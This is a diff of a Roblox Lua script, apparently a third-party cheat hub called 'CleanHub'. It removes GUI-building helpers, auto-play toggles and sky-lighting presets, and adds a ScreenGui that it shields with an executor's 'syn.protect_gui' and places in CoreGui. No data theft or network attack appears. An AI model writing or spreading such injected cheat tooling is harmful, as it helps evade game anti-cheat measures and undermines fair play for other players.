-				Lighting.ClockTime=_alLightOrig.ClockTime
-				Lighting.OutdoorAmbient=_alLightOrig.OutdoorAmbient
-				Lighting.Ambient=_alLightOrig.Ambient
-				Lighting.GlobalShadows=_alLightOrig.GlobalShadows
-				Lighting.EnvironmentDiffuseScale=_alLightOrig.EnvironmentDiffuseScale
-				Lighting.EnvironmentSpecularScale=_alLightOrig.EnvironmentSpecularScale
-				Lighting.FogStart=_alLightOrig.FogStart
-				Lighting.FogEnd=_alLightOrig.FogEnd
-			end)
-			_alLightOrig=nil
-		end
-		if State.potatoGraphicsEnabled then
-			task.defer(enablePotatoGraphics)
-		end
-		if Sky.current~="OFF"then
-			pcall(Sky.apply,Sky.current)
-		end
-	end
-	Perf.enableAntiLag=enableAntiLag
-	Perf.disableAntiLag=disableAntiLag
-	Perf.enablePotato=enablePotatoGraphics
-	Perf.disablePotato=disablePotatoGraphics
-	Perf.applyHideButtons=function(state)
-		State.hideButtons=state==true
-		if mobilePanel then
-			mobilePanel.Visible=not State.hideButtons
-		end
-	end
-end
-local leftCol=Instance.new("Frame",leftScroller)
-leftCol.Size=UDim2.new(1,0,0,0)
-leftCol.BackgroundTransparency=1
-leftCol.AutomaticSize=Enum.AutomaticSize.Y
-local leftLayout=Instance.new("UIListLayout",leftCol)
-leftLayout.SortOrder=Enum.SortOrder.LayoutOrder
-leftLayout.Padding=UDim.new(0,0)
-local rightCol=Instance.new("Frame",rightScroller)
-rightCol.Size=UDim2.new(1,0,0,0)
-rightCol.BackgroundTransparency=1
-rightCol.AutomaticSize=Enum.AutomaticSize.Y
-local rightLayout=Instance.new("UIListLayout",rightCol)
-rightLayout.SortOrder=Enum.SortOrder.LayoutOrder
-rightLayout.Padding=UDim.new(0,0)
-local function addToColumn(col,element)
-	element.Parent=col
-	element.LayoutOrder=#col:GetChildren()+1
-end
-local function mkRowCard(row)
-	local card=Instance.new("Frame",row)
-	card.Name="Card"
-	card.Size=UDim2.new(1,-6,1,-4)
-	card.Position=UDim2.new(0,3,0,2)
-	card.BackgroundColor3=C.rowBg
-	card.BackgroundTransparency=0.7
-	card.BorderSizePixel=0
-	card.ZIndex=1
-	mkCorner(card,10)
-	local cardStroke=mkStroke(card,C.rowBorder,1)
-	cardStroke.Transparency=0.5
-	return card
-end
-local function makeGapInCol(col,px)
-	local f=Instance.new("Frame")
-	f.Size=UDim2.new(1,0,0,px or 4)
-	f.BackgroundTransparency=1
-	f.BorderSizePixel=0
-	addToColumn(col,f)
-end
-local function makeSectionHeaderInCol(col,label)
-	local wrap=Instance.new("Frame")
-	wrap.Size=UDim2.new(1,0,0,20)
-	wrap.BackgroundTransparency=1
-	wrap.BorderSizePixel=0
-	local text=label and label:upper()or""
-	local bar=Instance.new("Frame",wrap)
-	bar.Size=UDim2.new(0,3,0,11)
-	bar.Position=UDim2.new(0,6,0.5,-5)
-	bar.BackgroundColor3=C.red
-	bar.BorderSizePixel=0
-	mkCorner(bar,2)
-	local tw=game:GetService("TextService"):GetTextSize(text,10,Enum.Font.GothamBlack,Vector2.new(400,20)).X
-	local rule=Instance.new("Frame",wrap)
-	rule.Size=UDim2.new(1,-(tw+26),0,1)
-	rule.Position=UDim2.new(0,tw+20,0.5,0)
-	rule.BackgroundColor3=C.red
-	rule.BorderSizePixel=0
-	local ruleGrad=Instance.new("UIGradient",rule)
-	ruleGrad.Transparency=NumberSequence.new(0.35,1)
-	local lbl=Instance.new("TextLabel",wrap)
-	lbl.Size=UDim2.new(1,-20,1,0)
-	lbl.Position=UDim2.new(0,14,0,0)
-	lbl.BackgroundTransparency=1
-	lbl.Text=text
-	lbl.TextColor3=C.sectionTxt
-	lbl.Font=Enum.Font.GothamBlack
-	lbl.TextSize=10
-	lbl.TextStrokeTransparency=0.3
-	lbl.TextStrokeColor3=Color3.fromRGB(0,0,0)
-	lbl.TextXAlignment=Enum.TextXAlignment.Left
-	addToColumn(col,wrap)
-end
-local function makeInputRowInCol(col,label,default,onChange)
-	local row=Instance.new("Frame")
-	row.Size=UDim2.new(1,0,0,34)
-	row.BackgroundTransparency=1
-	row.BorderSizePixel=0
-	mkRowCard(row)
-	local lbl=Instance.new("TextLabel",row)
-	lbl.Size=UDim2.new(1,-72,1,0)
-	lbl.Position=UDim2.new(0,8,0,0)
-	lbl.BackgroundTransparency=1
-	lbl.Text=label
-	pcall(function()
-		lbl.AutoLocalize=false
-	end)
-	lbl.TextColor3=C.rowLabel
-	lbl.Font=Enum.Font.GothamBold
-	lbl.TextSize=10
-	lbl.TextXAlignment=Enum.TextXAlignment.Left
-	lbl.TextTruncate=Enum.TextTruncate.AtEnd
-	local box=Instance.new("TextBox",row)
-	box.Size=UDim2.new(0,50,0,24)
-	box.Position=UDim2.new(1,-62,0.5,-12)
-	box.BackgroundColor3=C.inputBg
-	box.BackgroundTransparency=0.7
-	box.BorderSizePixel=0
-	box.Text=tostring(default)
-	box.TextColor3=C.inputTxt
-	box.Font=Enum.Font.GothamBold
-	box.TextSize=11
-	box.ClearTextOnFocus=false
-	box.ZIndex=8
-	mkCorner(box,6)
-	local bs=Instance.new("UIStroke",box)
-	bs.Color=C.inputBorder
-	bs.Thickness=1
-	bs.Transparency=0.25
-	box.Focused:Connect(function()
-		TweenService:Create(bs,TweenInfo.new(0.12),{Color=C.inputFocus,Transparency=0.45}):Play()
-	end)
-	box.FocusLost:Connect(function()
-		TweenService:Create(bs,TweenInfo.new(0.12),{Color=C.inputBorder,Transparency=0.25}):Play()
-		if onChange then
-			local n=tonumber(box.Text)
-			if n then
-				onChange(n)
-			else
-				box.Text=tostring(default)
-			end
-			Config.request()
-		end
-	end)
-	addToColumn(col,row)
-	return box,row
-end
-local function getKeyDisplayName(kc)
-	if typeof(kc)~="EnumItem"or kc==Enum.KeyCode.Unknown then
-		return"None"
-	end
-	return kc.Name
-end
-local function makeKeyBox(parent,keyName,rightOffset)
-	local kbtn=Instance.new("TextButton",parent)
-	kbtn.Size=UDim2.new(0,48,0,20)
-	kbtn.AnchorPoint=Vector2.new(1,0.5)
-	kbtn.Position=UDim2.new(1,-rightOffset,0.5,0)
-	kbtn.BackgroundColor3=C.chipBg
-	kbtn.BackgroundTransparency=0.15
-	kbtn.BorderSizePixel=0
-	kbtn.Text=getKeyDisplayName(Keys[keyName])
-	kbtn.TextColor3=C.chipTxt
-	kbtn.Font=Enum.Font.GothamBold
-	kbtn.TextSize=10
-	kbtn.TextScaled=true
-	kbtn.AutoButtonColor=false
-	kbtn.ZIndex=9
-	local sz=Instance.new("UITextSizeConstraint",kbtn)
-	sz.MaxTextSize=10
-	sz.MinTextSize=6
-	local pad=Instance.new("UIPadding",kbtn)
-	pad.PaddingLeft=UDim.new(0,3)
-	pad.PaddingRight=UDim.new(0,3)
-	mkCorner(kbtn,6)
-	local ks=mkStroke(kbtn,C.chipBorder,1)
-	local listening=false
-	local lconn
-	local prevText=kbtn.Text
-	local listenStart=0
-	local function stopL(key,assign)
-		listening=false
-		if lconn then
-			lconn:Disconnect()
-			lconn=nil
-		end
-		TweenService:Create(ks,TweenInfo.new(0.12),{Color=C.chipBorder}):Play()
-		if assign then
-			if key~=Enum.KeyCode.Unknown then
-				for name,v in pairs(Keys)do
-					if name~=keyName and v==key then
-						Keys[name]=Enum.KeyCode.Unknown
-						if UI.keybinds[name]then
-							UI.keybinds[name].Text="None"
-						end
-					end
-				end
-			end
-			Keys[keyName]=key
-			kbtn.Text=getKeyDisplayName(key)
-			Config.request()
-		else
-			kbtn.Text=prevText
-		end
-	end
-	kbtn.MouseButton1Click:Connect(function()
-		if listening then
-			stopL(nil,false)
-			return
-		end
-		prevText=kbtn.Text
-		listening=true
-		listenStart=tick()
-		kbtn.Text="..."
-		TweenService:Create(ks,TweenInfo.new(0.12),{Color=C.inputFocus}):Play()
-		lconn=UIS.InputBegan:Connect(function(inp)
-			if not listening then
-				return
-			end
-			local t=inp.UserInputType
-			local isGp=t==Enum.UserInputType.Gamepad1
-				or t==Enum.UserInputType.Gamepad2
-				or t==Enum.UserInputType.Gamepad3
-				or t==Enum.UserInputType.Gamepad4
-			if t~=Enum.UserInputType.Keyboard and not isGp then
-				return
-			end
-			local kc=inp.KeyCode
-			if kc==Enum.KeyCode.Unknown then
-				return
-			end
-			if kc==Enum.KeyCode.Escape then
-				stopL(nil,false)
-				return
-			end
-			if isGp and tick()-listenStart<0.15 then
-				return
-			end
-			if kc==Enum.KeyCode.Backspace or kc==Enum.KeyCode.Delete then
-				stopL(Enum.KeyCode.Unknown,true)
-				return
-			end
-			stopL(kc,true)
-		end)
-	end)
-	UI.keybinds[keyName]=kbtn
-	return kbtn
-end
-local function makeKeyOnlyRow(col,label,keyName)
-	local row=Instance.new("Frame")
-	row.Size=UDim2.new(1,0,0,34)
-	row.BackgroundTransparency=1
-	row.BorderSizePixel=0
-	mkRowCard(row)
-	local lbl=Instance.new("TextLabel",row)
-	lbl.Size=UDim2.new(1,-70,1,0)
-	lbl.Position=UDim2.new(0,6,0,0)
-	lbl.BackgroundTransparency=1
-	lbl.Text=label
-	lbl.TextColor3=C.rowLabel
-	lbl.Font=Enum.Font.GothamBold
-	lbl.TextSize=10
-	lbl.TextXAlignment=Enum.TextXAlignment.Left
-	lbl.TextTruncate=Enum.TextTruncate.AtEnd
-	makeKeyBox(row,keyName,8)
-	addToColumn(col,row)
-end
-local function makeModeRowInCol(col,title,keyName,onClick)
-	local row=Instance.new("Frame")
-	row.Size=UDim2.new(1,0,0,38)
-	row.BackgroundTransparency=1
-	row.BorderSizePixel=0
-	local card=mkRowCard(row)
-	local titleLbl=Instance.new("TextLabel",row)
-	titleLbl.Size=UDim2.new(1,-66,1,0)
-	titleLbl.Position=UDim2.new(0,8,0,0)
-	titleLbl.BackgroundTransparency=1
-	titleLbl.Text=title
-	titleLbl.TextColor3=C.rowLabel
-	titleLbl.Font=Enum.Font.GothamBold
-	titleLbl.TextSize=10
-	titleLbl.TextXAlignment=Enum.TextXAlignment.Left
-	titleLbl.TextTruncate=Enum.TextTruncate.AtEnd
-	titleLbl.ZIndex=4
-	local subLbl=Instance.new("TextLabel",row)
-	subLbl.Size=UDim2.new(1,-66,0,12)
-	subLbl.Position=UDim2.new(0,8,0,21)
-	subLbl.BackgroundTransparency=1
-	subLbl.Text=""
-	subLbl.TextColor3=C.subTxt
-	subLbl.Font=Enum.Font.GothamBold
-	subLbl.TextSize=8
-	subLbl.TextXAlignment=Enum.TextXAlignment.Left
-	subLbl.ZIndex=4
-	local clk=Instance.new("TextButton",row)
-	clk.Size=UDim2.new(1,0,1,0)
-	clk.BackgroundTransparency=1
-	clk.Text=""
-	clk.AutoButtonColor=false
-	clk.ZIndex=5
-	clk.MouseButton1Click:Connect(onClick)
-	makeKeyBox(row,keyName,8)
-	addToColumn(col,row)
-	return function(active,sub)
-		sub=sub or""
-		subLbl.Text=sub
-		if sub==""then
-			titleLbl.Position=UDim2.new(0,8,0,0)
-			titleLbl.Size=UDim2.new(1,-66,1,0)
-		else
-			titleLbl.Position=UDim2.new(0,8,0,4)
-			titleLbl.Size=UDim2.new(1,-66,0,16)
-		end
-		local info=TweenInfo.new(0.16,Enum.EasingStyle.Quint,Enum.EasingDirection.Out)
-		TweenService:Create(card,info,{
-			BackgroundColor3=active and C.modeOn or C.rowBg,
-			BackgroundTransparency=active and 0.1 or 0.7,
-		}):Play()
-		TweenService:Create(titleLbl,info,{TextColor3=active and WHITE_PURE or C.rowLabel}):Play()
-		TweenService:Create(subLbl,info,{
-			TextColor3=active and Theme.c(255,215,220)or C.subTxt,
-		}):Play()
-	end
-end
-local function makeToggleRowInCol(col,label,defaultOn,onToggle,keyName)
-	local row=Instance.new("Frame")
-	row.Size=UDim2.new(1,0,0,34)
-	row.BackgroundTransparency=1
-	row.BorderSizePixel=0
-	mkRowCard(row)
-	local div=Instance.new("Frame",row)
-	div.Size=UDim2.new(1,-12,0,1)
-	div.Position=UDim2.new(0,6,1,-1)
-	div.BackgroundColor3=C.rowBorder
-	div.BackgroundTransparency=1
-	div.BorderSizePixel=0
-	local lbl=Instance.new("TextLabel",row)
-	lbl.Size=UDim2.new(1,keyName and-102 or-55,1,0)
-	lbl.Position=UDim2.new(0,6,0,0)
-	lbl.BackgroundTransparency=1
-	lbl.Text=label
-	lbl.TextColor3=C.rowLabel
-	lbl.Font=Enum.Font.GothamBold
-	lbl.TextSize=10
-	lbl.TextXAlignment=Enum.TextXAlignment.Left
-	lbl.TextTruncate=Enum.TextTruncate.AtEnd
-	local pillBg=Instance.new("Frame",row)
-	pillBg.Size=UDim2.new(0,34,0,18)
-	pillBg.Position=UDim2.new(1,-40,0.5,-9)
-	pillBg.BackgroundColor3=defaultOn and C.pillOn or C.pillOff
-	pillBg.BackgroundTransparency=defaultOn and 0 or 0.2
-	pillBg.BorderSizePixel=0
-	pillBg.ZIndex=7
-	mkCorner(pillBg,9)
-	local pillStroke=mkStroke(pillBg,defaultOn and C.pillOn or C.pillBorder,1)
-	pillStroke.Transparency=0.45
-	local dot=Instance.new("Frame",pillBg)
-	dot.Size=UDim2.new(0,13,0,13)
-	dot.Position=defaultOn and UDim2.new(1,-16,0.5,-6)or UDim2.new(0,3,0.5,-6)
-	dot.BackgroundColor3=defaultOn and C.dotOn or C.dotOff
-	dot.BorderSizePixel=0
-	dot.ZIndex=8
-	Instance.new("UICorner",dot).CornerRadius=UDim.new(1,0)
-	local shine=Instance.new("Frame",dot)
-	shine.Size=UDim2.new(1,-4,0,4)
-	shine.Position=UDim2.new(0,2,0,2)
-	shine.BackgroundColor3=WHITE_PURE
-	shine.BackgroundTransparency=0.72
-	shine.BorderSizePixel=0
-	shine.ZIndex=9
-	mkCorner(shine,4)
-	local isOn=defaultOn or false
-	local function setV(on)
-		isOn=on
-		local info=TweenInfo.new(0.18,Enum.EasingStyle.Quad,Enum.EasingDirection.Out)
-		TweenService:Create(pillBg,info,{
-			BackgroundColor3=on and C.pillOn or C.pillOff,
-			BackgroundTransparency=on and 0 or 0.2,
-		}):Play()
-		TweenService:Create(pillStroke,info,{
-			Color=on and C.pillOn or C.pillBorder,
-			Transparency=on and 0.2 or 0.45,
-			Thickness=on and 1.5 or 1,
-		}):Play()
-		TweenService:Create(dot,info,{
-			Position=on and UDim2.new(1,-16,0.5,-6)or UDim2.new(0,3,0.5,-6),
-			BackgroundColor3=on and C.dotOn or C.dotOff,
-		}):Play()
-	end
-	local function toggle()
-		isOn=not isOn
-		setV(isOn)
-		if onToggle then
-			pcall(onToggle,isOn)
-		end
-		Config.request()
-	end
-	local clk=Instance.new("TextButton",row)
-	clk.Size=UDim2.new(1,keyName and-102 or-55,1,0)
-	clk.BackgroundTransparency=1
-	clk.Text=""
-	clk.ZIndex=5
-	clk.BorderSizePixel=0
-	clk.MouseButton1Click:Connect(toggle)
-	local pClk=Instance.new("TextButton",pillBg)
-	pClk.Size=UDim2.new(1,0,1,0)
-	pClk.BackgroundTransparency=1
-	pClk.Text=""
-	pClk.ZIndex=9
-	pClk.BorderSizePixel=0
-	pClk.MouseButton1Click:Connect(toggle)
-	if keyName then
-		makeKeyBox(row,keyName,44)
-	end
-	addToColumn(col,row)
-	return setV,lbl,row
-end
-local function makeImageSelectorRowInCol(col,title,onStep)
-	local row=Instance.new("Frame")
-	row.Size=UDim2.new(1,0,0,46)
-	row.BackgroundTransparency=1
-	row.BorderSizePixel=0
-	mkRowCard(row)
-	local cap=Instance.new("TextLabel",row)
-	cap.Size=UDim2.new(1,-16,0,14)
-	cap.Position=UDim2.new(0,8,0,4)
-	cap.BackgroundTransparency=1
-	cap.Text=title
-	cap.TextColor3=C.rowLabel
-	cap.Font=Enum.Font.GothamBold
-	cap.TextSize=10
-	cap.TextXAlignment=Enum.TextXAlignment.Left
-	local pillBox=Instance.new("Frame",row)
-	pillBox.Size=UDim2.new(1,-16,0,22)
-	pillBox.Position=UDim2.new(0,8,0,20)
-	pillBox.BackgroundColor3=C.inputBg
-	pillBox.BackgroundTransparency=0.08
-	pillBox.BorderSizePixel=0
-	pillBox.ZIndex=8
-	mkCorner(pillBox,11)
-	local pst=mkStroke(pillBox,C.inputBorder,1)
-	pst.Transparency=0.25
-	local preview=Instance.new("Frame",pillBox)
-	preview.Size=UDim2.new(1,-52,1,-4)
-	preview.Position=UDim2.new(0,26,0,2)
-	preview.BackgroundColor3=BLACK_PURE
-	preview.BorderSizePixel=0
-	preview.ClipsDescendants=true
-	preview.ZIndex=9
-	mkCorner(preview,7)
-	local img=Instance.new("ImageLabel",preview)
-	img.Size=UDim2.new(1,0,1,0)
-	img.BackgroundTransparency=1
-	img.BorderSizePixel=0
-	img.ScaleType=Enum.ScaleType.Crop
-	img.Image=""
-	img.Visible=false
-	img.ZIndex=10
-	local shade=Instance.new("Frame",preview)
-	shade.Size=UDim2.new(1,0,1,0)
-	shade.BackgroundColor3=BLACK_PURE
-	shade.BackgroundTransparency=0.45
-	shade.BorderSizePixel=0
-	shade.ZIndex=11
-	local name=Instance.new("TextLabel",preview)
-	name.Size=UDim2.new(1,0,1,0)
-	name.BackgroundTransparency=1
-	name.Text=""
-	name.TextColor3=WHITE_PURE
-	name.TextStrokeColor3=BLACK_PURE
-	name.TextStrokeTransparency=0.3
-	name.Font=Enum.Font.GothamBlack
-	name.TextSize=11
-	name.ZIndex=12
-	local function arrow(symbol,atRight,dir)
-		local b=Instance.new("TextButton",pillBox)
-		b.Size=UDim2.new(0,26,1,0)
-		b.Position=atRight and UDim2.new(1,-26,0,0)or UDim2.new(0,0,0,0)
-		b.BackgroundTransparency=1
-		b.Text=symbol
-		b.TextColor3=C.redSoft
-		b.Font=Enum.Font.GothamBlack
-		b.TextSize=20
-		b.AutoButtonColor=false
-		b.ZIndex=12
-		b.MouseEnter:Connect(function()
-			TweenService:Create(b,TweenInfo.new(0.1),{TextColor3=WHITE_PURE}):Play()
-		end)
-		b.MouseLeave:Connect(function()
-			TweenService:Create(b,TweenInfo.new(0.15),{TextColor3=C.redSoft}):Play()
-		end)
-		b.MouseButton1Click:Connect(function()
-			onStep(dir)
-			Config.request()
-		end)
-	end
-	arrow("‹",false,-1)
-	arrow("›",true,1)
-	addToColumn(col,row)
-	return function(id,label)
-		img.Image=id or""
-		img.Visible=id~=nil and id~=""
-		name.Text=label and label:upper()or""
-		name.TextColor3=C.redSoft:Lerp(WHITE_PURE,0.35)
-		pst.Color=C.red
-	end
-end
-local function makeSelectorRowInCol(col,title,defaultText,onStep)
-	local row=Instance.new("Frame")
-	row.Size=UDim2.new(1,0,0,46)
-	row.BackgroundTransparency=1
-	row.BorderSizePixel=0
-	mkRowCard(row)
-	local cap=Instance.new("TextLabel",row)
-	cap.Size=UDim2.new(1,-16,0,14)
-	cap.Position=UDim2.new(0,8,0,4)
-	cap.BackgroundTransparency=1
-	cap.Text=title
-	cap.TextColor3=C.rowLabel
-	cap.Font=Enum.Font.GothamBold
-	cap.TextSize=10
-	cap.TextXAlignment=Enum.TextXAlignment.Left
-	local pillBox=Instance.new("Frame",row)
-	pillBox.Size=UDim2.new(1,-16,0,22)
-	pillBox.Position=UDim2.new(0,8,0,20)
-	pillBox.BackgroundColor3=C.inputBg
-	pillBox.BackgroundTransparency=0.08
-	pillBox.BorderSizePixel=0
-	pillBox.ZIndex=8
-	mkCorner(pillBox,11)
-	local pst=Instance.new("UIStroke",pillBox)
-	pst.Color=C.inputBorder
-	pst.Thickness=1
-	pst.Transparency=0.25
-	local lbl=Instance.new("TextLabel",pillBox)
-	lbl.Size=UDim2.new(1,-52,1,0)
-	lbl.Position=UDim2.new(0,26,0,0)
-	lbl.BackgroundTransparency=1
-	lbl.Text=defaultText
-	lbl.TextColor3=WHITE_PURE
-	lbl.Font=Enum.Font.GothamBold
-	lbl.TextSize=10
-	lbl.TextTruncate=Enum.TextTruncate.AtEnd
-	lbl.ZIndex=9
-	local function arrow(symbol,atRight,dir)
-		local b=Instance.new("TextButton",pillBox)
-		b.Size=UDim2.new(0,26,1,0)
-		b.Position=atRight and UDim2.new(1,-26,0,0)or UDim2.new(0,0,0,0)
-		b.BackgroundTransparency=1
-		b.Text=symbol
-		b.TextColor3=C.redSoft
-		b.Font=Enum.Font.GothamBlack
-		b.TextSize=20
-		b.AutoButtonColor=false
-		b.ZIndex=10
-		b.MouseEnter:Connect(function()
-			TweenService:Create(b,TweenInfo.new(0.1),{TextColor3=WHITE_PURE}):Play()
-		end)
-		b.MouseLeave:Connect(function()
-			TweenService:Create(b,TweenInfo.new(0.15),{TextColor3=C.redSoft}):Play()
-		end)
-		b.MouseButton1Click:Connect(function()
-			onStep(dir)
-			Config.request()
-		end)
-	end
-	arrow("‹",false,-1)
-	arrow("›",true,1)
-	addToColumn(col,row)
-	return lbl
-end
-function AutoPlay.disableLeft()
-	if State.autoLeftEnabled then
-		State.autoLeftEnabled=false
-		if UI.stack.autoLeft then
-			UI.stack.autoLeft.setOn(false)
-		end
-		if UI.toggles.autoLeft then
-			UI.toggles.autoLeft(false)
-		end
-		AutoPlay.stopLeft()
-	end
-end
-function AutoPlay.disableRight()
-	if State.autoRightEnabled then
-		State.autoRightEnabled=false
-		if UI.stack.autoRight then
-			UI.stack.autoRight.setOn(false)
-		end
-		if UI.toggles.autoRight then
-			UI.toggles.autoRight(false)
-		end
-		AutoPlay.stopRight()
-	end
-end
-do
-	local Lighting=game:GetService("Lighting")
-	local TAG="_CleanHubSky"
-local SKY_PRESETS_LIST={
-	"OFF","Crimson","Neon City","Amethyst","Golden Hour","Frost Moon","Rose Gold","Abyss","Matrix",
-	"Candy","Retro Sun","Night","Aurora","Sunset","Galaxy","Cyber","Sakura","Pink Night",
-	"Blood Moon","Emerald Dawn","Volcanic","Arctic","Midnight Ocean","Vaporwave","Toxic",
-	"Solar Eclipse","Hellscape","Heaven","Storm","Sunrise","Deep Space","Lavender Dream","Inferno",
-	"Mint Sky",
+
+local CleanHubGui=Instance.new("ScreenGui")
+CleanHubGui.Name=CleanHubGuiName; CleanHubGui.IgnoreGuiInset=true; CleanHubGui.ResetOnSpawn=false; CleanHubGui.DisplayOrder=100000
+CleanHubGui.ZIndexBehavior=Enum.ZIndexBehavior.Global
+pcall(function() if syn and syn.protect_gui then syn.protect_gui(CleanHubGui) end end)
+if not pcall(function() CleanHubGui.Parent=game:GetService("CoreGui") end) then CleanHubGui.Parent=CleanHubPlayer:WaitForChild("PlayerGui") end
+
+local CleanHubAssets={
+    "rbxassetid://102527460927859",
+    "rbxassetid://115218770459100",
+    "rbxassetid://79239854929751",
+    "rbxassetid://132491364078344",
+    "rbxassetid://88405482927089",
 }
-local SKY_PRESETS={
-	["OFF"]={kind="off"},
-	["Crimson"]={
-		clock=21,
-		brightness=1.8,
-		ambient={105,25,35},
-		outAmb={125,35,45},
-		sky={stars=2600,moon=20,sun=0,moonTex=true},
-		atm={dens=0.55,color={190,40,55},decay={95,12,24},glare=0.8,haze=2.0},
-		clouds={cover=0.45,dens=0.5,color={110,28,38}},
-	},
-	["Neon City"]={
-		clock=21.5,
-		brightness=2.5,
-		ambient={35,65,115},
-		outAmb={45,80,135},
-		sky={stars=1800,moon=12},
-		atm={dens=0.42,color={70,130,255},decay={210,30,210},glare=2.4,haze=2.2},
-		clouds={cover=0.4,dens=0.55,color={120,90,200}},
-	},
-	["Amethyst"]={
-		clock=19.5,
-		brightness=2.3,
-		ambient={95,65,145},
-		outAmb={120,85,170},
-		sky={stars=3200,moon=18,sun=0,moonTex=true},
-		atm={dens=0.48,color={170,100,255},decay={75,40,150},glare=1.1,haze=1.7},
-	},
-	["Golden Hour"]={
-		clock=17.2,
-		brightness=3.0,
-		ambient={185,135,75},
-		outAmb={205,150,85},
-		sky={stars=0,sun=22,moon=0},
-		atm={dens=0.4,color={255,190,95},decay={255,120,45},glare=2.2,haze=1.8},
-		clouds={cover=0.5,dens=0.45,color={255,210,145}},
-	},
-	["Frost Moon"]={
-		clock=0.5,
-		brightness=1.8,
-		ambient={80,105,145},
-		outAmb={95,120,165},
-		sky={stars=6500,moon=28,sun=0,moonTex=true},
-		atm={dens=0.45,color={125,185,255},decay={45,80,145},glare=0.6,haze=1.4},
-		clouds={cover=0.35,dens=0.4,color={180,220,255}},
-	},
-	["Rose Gold"]={
-		clock=18,
-		brightness=2.6,
-		ambient={170,95,115},
-		outAmb={195,120,140},
-		sky={stars=300,sun=17,moon=0},
-		atm={dens=0.42,color={255,170,185},decay={175,70,95},glare=1.7,haze=1.9},
-		clouds={cover=0.55,dens=0.5,color={255,205,195}},
-	},
-	["Abyss"]={
-		clock=1,
-		brightness=1.1,
-		ambient={25,35,75},
-		outAmb={30,45,90},
-		sky={stars=9000,moon=16,sun=0,moonTex=true},
-		atm={dens=0.28,color={30,60,150},decay={5,10,45},glare=0.2,haze=0.4},
-	},
-	["Matrix"]={
-		clock=2,
-		brightness=1.7,
-		ambient={35,100,50},
-		outAmb={45,115,60},
-		sky={stars=2400,moon=10,sun=0},
-		atm={dens=0.5,color={70,210,95},decay={20,95,35},glare=1.7,haze=2.1},
-		clouds={cover=0.55,dens=0.7,color={35,125,65}},
-	},
-	["Candy"]={
-		clock=14,
-		brightness=3.4,
-		ambient={180,135,195},
-		outAmb={205,155,215},
-		sky={stars=1200,moon=0,sun=12},
-		atm={dens=0.35,color={255,170,220},decay={125,210,255},glare=1.8,haze=1.5},
-		clouds={cover=0.6,dens=0.45,color={250,220,255}},
-	},
-	["Retro Sun"]={
-		clock=16.5,
-		brightness=2.6,
-		ambient={180,95,155},
-		outAmb={205,110,170},
-		sky={stars=0,sun=24,moon=0},
-		atm={dens=0.46,color={255,150,95},decay={125,45,180},glare=2.5,haze=2.4},
-		clouds={cover=0.4,dens=0.5,color={255,185,125}},
-	},
-	["Night"]={
-		clock=22,
-		brightness=2,
-		ambient={110,100,130},
-		outAmb={120,110,140},
-		sky={stars=4000,moon=18,sun=0,moonTex=true},
-		atm={dens=0.45,color={120,60,180},decay={60,20,100},glare=0.5,haze=1.2},
-	},
-	["Aurora"]={
-		clock=14,
-		brightness=3,
-		ambient={150,120,150},
-		outAmb={160,130,150},
-		atm={dens=0.55,color={255,80,200},decay={255,20,150},glare=2.5,haze=3},
-		clouds={cover=0.7,dens=0.7,color={255,240,250}},
-	},
-	["Sunset"]={
-		clock=17.2,
-		brightness=2.5,
-		ambient={170,120,100},
-		outAmb={180,130,110},
-		sky={stars=0,sun=25,moon=0},
-		atm={dens=0.5,color={255,130,60},decay={255,80,30},glare=2,haze=2.5},
-		clouds={cover=0.55,dens=0.55,color={255,200,140}},
-	},
-	["Galaxy"]={
-		clock=0,
-		brightness=1.5,
-		ambient={70,60,100},
-		outAmb={80,70,110},
-		sky={stars=10000,moon=30,sun=0},
-		atm={dens=0.15,color={40,20,80},decay={20,10,50},glare=0.3,haze=0.5},
-	},
-	["Cyber"]={
-		clock=21,
-		brightness=2.2,
-		ambient={90,130,170},
-		outAmb={100,140,180},
-		sky={stars=2000,moon=12},
-		atm={dens=0.4,color={0,200,255},decay={150,0,255},glare=2,haze=2},
-		clouds={cover=0.4,dens=0.6,color={100,200,255}},
-	},
-	["Sakura"]={
-		clock=11,
-		brightness=3.5,
-		ambient={170,150,160},
-		outAmb={180,160,170},
-		sky={sun=8},
-		atm={dens=0.3,color={255,200,220},decay={255,170,200},glare=1,haze=1.5},
-		clouds={cover=0.6,dens=0.4,color={255,250,252}},
-	},
-	["Pink Night"]={
-		clock=23,
-		brightness=2.2,
-		ambient={120,60,110},
-		outAmb={140,70,120},
-		sky={stars=5000,moon=22,sun=0,moonTex=true},
-		atm={dens=0.5,color={255,80,180},decay={140,30,100},glare=0.7,haze=1.4},
-		clouds={cover=0.3,dens=0.5,color={180,90,150}},
-	},
-	["Blood Moon"]={
-		clock=22.5,
-		brightness=1.6,
-		ambient={130,40,40},
-		outAmb={150,50,50},
-		sky={stars=1500,moon=28,sun=0,moonTex=true},
-		atm={dens=0.6,color={220,30,30},decay={120,10,10},glare=1.4,haze=2},
-		clouds={cover=0.5,dens=0.7,color={120,30,30}},
-	},
-	["Emerald Dawn"]={
-		clock=6.5,
-		brightness=2.8,
-		ambient={130,170,140},
-		outAmb={140,180,150},
-		sky={sun=18,moon=0,stars=0},
-		atm={dens=0.4,color={80,200,140},decay={40,150,90},glare=1.8,haze=2.2},
-		clouds={cover=0.5,dens=0.5,color={200,255,220}},
-	},
-	["Volcanic"]={
-		clock=19,
-		brightness=2,
-		ambient={180,80,40},
-		outAmb={200,90,50},
-		sky={stars=200,sun=12,moon=0},
-		atm={dens=0.75,color={255,60,0},decay={180,20,0},glare=3,haze=3.5},
-		clouds={cover=0.8,dens=0.9,color={120,40,20}},
-	},
-	["Arctic"]={
-		clock=9,
-		brightness=3.2,
-		ambient={200,220,235},
-		outAmb={210,230,245},
-		sky={sun=10,stars=0,moon=0},
-		atm={dens=0.3,color={180,220,255},decay={140,200,240},glare=1.5,haze=1.8},
-		clouds={cover=0.7,dens=0.6,color={250,253,255}},
-	},
-	["Midnight Ocean"]={
-		clock=1.5,
-		brightness=1.7,
-		ambient={60,90,130},
-		outAmb={70,100,140},
-		sky={stars=6000,moon=24,sun=0,moonTex=true},
-		atm={dens=0.5,color={20,60,140},decay={10,30,90},glare=0.6,haze=1.5},
-	},
-	["Vaporwave"]={
-		clock=19.5,
-		brightness=2.4,
-		ambient={180,120,200},
-		outAmb={190,130,210},
-		sky={stars=1000,moon=14},
-		atm={dens=0.45,color={255,100,220},decay={120,60,255},glare=2.2,haze=2.4},
-		clouds={cover=0.55,dens=0.55,color={200,150,255}},
-	},
-	["Toxic"]={
-		clock=13,
-		brightness=2.5,
-		ambient={140,180,80},
-		outAmb={150,190,90},
-		atm={dens=0.55,color={100,220,40},decay={60,150,20},glare=1.8,haze=2.6},
